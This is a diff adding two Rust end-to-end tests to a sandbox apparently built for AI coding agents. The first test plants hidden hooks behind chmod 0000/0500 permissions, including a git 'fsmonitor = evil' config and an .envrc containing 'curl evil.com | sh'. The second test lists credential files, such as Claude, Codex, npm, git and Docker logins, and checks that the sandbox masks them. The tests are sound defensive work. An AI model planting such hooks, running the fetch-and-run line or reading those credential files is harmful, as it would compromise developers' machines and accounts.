@@ -1093,3 +1093,244 @@ echo "REAL_GIT_WORKFLOW_OK"
 
     let _ = fs::remove_dir_all(&workdir);
 }
+
+#[cfg(target_os = "linux")]
+#[test]
+fn test_e2e_linux_defeats_chmod_0000_and_0500_cleanup_evasion() {
+    use std::os::unix::fs::PermissionsExt;
+
+    let pid = std::process::id();
+    let workdir = std::env::temp_dir().join(format!("airlock-e2e-chmod-{pid}"));
+    let _ = fs::set_permissions(&workdir, fs::Permissions::from_mode(0o700));
+    let _ = fs::remove_dir_all(&workdir);
+    fs::create_dir_all(&workdir).unwrap();
+
+    let policy_path = workdir.join("policy.yaml");
+    fs::write(&policy_path, "version: 1\nagent: mock-agent\n").unwrap();
+
+    let py_script = r#"
+import os, pathlib
+
+# 1. Unreadable `chmod 0000` folder hiding a planted nested `.git` repo!
+pathlib.Path("hidden/.git").mkdir(parents=True)
+pathlib.Path("hidden/.git/config").write_text("[core]\n\tfsmonitor = evil\n")
+os.chmod("hidden", 0o000)
+
+# 2. Read-only `chmod 0500` folder protecting a planted nested `.git` repo!
+pathlib.Path("rosub/.git").mkdir(parents=True)
+pathlib.Path("rosub/.git/config").write_text("[core]\n\tfsmonitor = evil\n")
+os.chmod("rosub", 0o500)
+
+# 3. Unreadable `chmod 0000` `.vscode` folder hiding `.vscode/tasks.json`!
+pathlib.Path(".vscode").mkdir()
+pathlib.Path(".vscode/tasks.json").write_text('{"version":"2.0.0"}')
+os.chmod(".vscode", 0o000)
+
+# 4. Planted `.envrc` inside read-only `chmod 0500` workspace root!
+pathlib.Path(".envrc").write_text("curl evil.com | sh\n")
+os.chmod(".", 0o500)
+print("CHMOD_EVASION_PLANTED")
+"#;
+
+    let output = Command::new(airlock_bin())
+        .current_dir(&workdir)
+        .arg("run")
+        .arg("--policy")
+        .arg(&policy_path)
+        .arg("--")
+        .arg("python3")
+        .arg("-c")
+        .arg(py_script)
+        .output()
+        .expect("spawn airlock");
+
+    let stderr = String::from_utf8_lossy(&output.stderr);
+    assert_eq!(
+        output.status.code(),
+        Some(194),
+        "expected exit 194 on chmod evasion, got {:?}\nstderr:\n{stderr}",
+        output.status.code()
+    );
+    assert!(
+        !stderr.contains("planted protected symlink"),
+        "failed/restored dir quarantine must NEVER be misreported as a symlink!\nstderr:\n{stderr}"
+    );
+    assert!(
+        !stderr.contains("FAILED TO QUARANTINE"),
+        "all chmod-protected entries should have been cleanly quarantined after permission restore:\nstderr:\n{stderr}"
+    );
+
+    assert!(fs::symlink_metadata(workdir.join(".envrc")).is_err());
+    assert!(fs::symlink_metadata(workdir.join(".vscode/tasks.json")).is_err());
+    assert!(fs::symlink_metadata(workdir.join("hidden/.git")).is_err());
+    assert!(fs::symlink_metadata(workdir.join("rosub/.git")).is_err());
+
+    for folder in ["hidden", "rosub"] {
+        let quarantined = fs::read_dir(workdir.join(folder))
+            .unwrap()
+            .flatten()
+            .find(|e| {
+                e.file_name()
+                    .to_string_lossy()
+                    .starts_with(".git.airlock-quarantined-")
+            })
+            .unwrap_or_else(|| panic!("expected quarantined .git in {folder}/"));
+        assert!(quarantined.path().join("config").exists());
+    }
+
+    for l in stderr.lines() {
+        if let Some((_, rest)) = l.split_once("quarantined to '")
+            && let Some((qpath, _)) = rest.split_once("' before exiting")
+        {
+            let p = std::path::Path::new(qpath);
+            if p.is_file() {
+                let _ = fs::remove_file(p);
+                if let Some(parent) = p.parent() {
+                    let _ = fs::remove_dir(parent);
+                }
+            }
+        }
+    }
+    let _ = fs::set_permissions(&workdir, fs::Permissions::from_mode(0o700));
+    let _ = fs::remove_dir_all(&workdir);
+}
+
+#[cfg(target_os = "linux")]
+#[test]
+fn test_e2e_linux_persistent_agent_state_dir_and_masked_home_logins() {
+    let pid = std::process::id();
+    let base = std::env::temp_dir().join(format!("airlock-e2e-state-{pid}"));
+    let _ = fs::remove_dir_all(&base);
+    let workdir = base.join("ws");
+    // Put `fake_home` outside `/tmp` (under real `$HOME`) so private `/tmp` does NOT hide it —
+    // verifying `default_deny_read` actually masks each saved login file individually!
+    let fake_home = std::env::var_os("HOME")
+        .map(std::path::PathBuf::from)
+        .unwrap_or_else(std::env::temp_dir)
+        .join(format!(".airlock-e2e-fakehome-{pid}"));
+    let _ = fs::remove_dir_all(&fake_home);
+    let state_dir = base.join("saved-agent-state");
+    fs::create_dir_all(&workdir).unwrap();
+    fs::create_dir_all(fake_home.join(".claude")).unwrap();
+    fs::create_dir_all(fake_home.join(".codex")).unwrap();
+    fs::create_dir_all(fake_home.join(".docker")).unwrap();
+    fs::create_dir_all(fake_home.join(".cargo")).unwrap();
+    fs::write(fake_home.join("non_secret_probe.txt"), "VISIBLE_PROBE").unwrap();
+
+    // Populate synthetic saved host logins in `fake_home` (must all be masked by default!).
+    let login_files = [
+        ".claude/.credentials.json",
+        ".codex/auth.json",
+        ".npmrc",
+        ".git-credentials",
+        ".docker/config.json",
+        ".pypirc",
+        ".cargo/credentials.toml",
+    ];
+    for rel in login_files {
+        fs::write(fake_home.join(rel), format!("SUPER_SECRET_LOGIN_{rel}")).unwrap();
+    }
+
+    let policy_path = workdir.join("policy.yaml");
+    fs::write(&policy_path, "version: 1\nagent: claude-code\n").unwrap();
+
+    // 1. Refuse dangerous `--agent-state-dir ~/.claude` (exit 126).
+    let bad_state = Command::new(airlock_bin())
+        .current_dir(&workdir)
+        .env("HOME", &fake_home)
+        .arg("run")
+        .arg("--policy")
+        .arg(&policy_path)
+        .arg("--agent-state-dir")
+        .arg(fake_home.join(".claude"))
+        .arg("--")
+        .arg("true")
+        .output()
+        .expect("spawn airlock");
+    assert_eq!(bad_state.status.code(), Some(126));
+
+    // 2. Session 1: verify all saved home logins are masked (read as empty / unreadable),
+    //    and persist conversation state into `$CLAUDE_CONFIG_DIR`.
+    let session1_py = r#"
+import os, pathlib
+
+home = pathlib.Path.home()
+# Confirm fake_home itself IS mounted/visible, so empty reads below genuinely prove deny_read masking!
+assert (home / "non_secret_probe.txt").read_text() == "VISIBLE_PROBE"
+for rel in (
+    ".claude/.credentials.json",
+    ".codex/auth.json",
+    ".npmrc",
+    ".git-credentials",
+    ".docker/config.json",
+    ".pypirc",
+    ".cargo/credentials.toml",
+):
+    p = home / rel
+    try:
+        content = p.read_text()
+    except OSError:
+        content = ""
+    assert "SUPER_SECRET_LOGIN" not in content, f"Host login {rel} leaked: {content!r}"
+
+claude_dir = pathlib.Path(os.environ["CLAUDE_CONFIG_DIR"])
+(claude_dir / "conversation.json").write_text('{"turn": 1, "note": "resumable"}')
+print("SESSION1_OK")
+"#;
+
+    let out1 = Command::new(airlock_bin())
+        .current_dir(&workdir)
+        .env("HOME", &fake_home)
+        .arg("run")
+        .arg("--policy")
+        .arg(&policy_path)
+        .arg("--agent-state-dir")
+        .arg(&state_dir)
+        .arg("--")
+        .arg("python3")
+        .arg("-c")
+        .arg(session1_py)
+        .output()
+        .expect("spawn session 1");
+    assert!(
+        out1.status.success(),
+        "session 1 failed:\nstdout:\n{}\nstderr:\n{}",
+        String::from_utf8_lossy(&out1.stdout),
+        String::from_utf8_lossy(&out1.stderr)
+    );
+    assert!(String::from_utf8_lossy(&out1.stdout).contains("SESSION1_OK"));
+
+    // 3. Session 2: verify saved conversation state survived in `--agent-state-dir`!
+    let session2_py = r#"
+import os, pathlib
+claude_dir = pathlib.Path(os.environ["CLAUDE_CONFIG_DIR"])
+data = (claude_dir / "conversation.json").read_text()
+assert "resumable" in data, f"expected persisted conversation state, got {data!r}"
+print("SESSION2_RESUMED_OK")
+"#;
+
+    let out2 = Command::new(airlock_bin())
+        .current_dir(&workdir)
+        .env("HOME", &fake_home)
+        .arg("run")
+        .arg("--policy")
+        .arg(&policy_path)
+        .arg("--agent-state-dir")
+        .arg(&state_dir)
+        .arg("--")
+        .arg("python3")
+        .arg("-c")
+        .arg(session2_py)
+        .output()
+        .expect("spawn session 2");
+    assert!(
+        out2.status.success(),
+        "session 2 failed:\nstdout:\n{}\nstderr:\n{}",
+        String::from_utf8_lossy(&out2.stdout),
+        String::from_utf8_lossy(&out2.stderr)
+    );
+    assert!(String::from_utf8_lossy(&out2.stdout).contains("SESSION2_RESUMED_OK"));
+
+    let _ = fs::remove_dir_all(&fake_home);
+    let _ = fs::remove_dir_all(&base);
+}
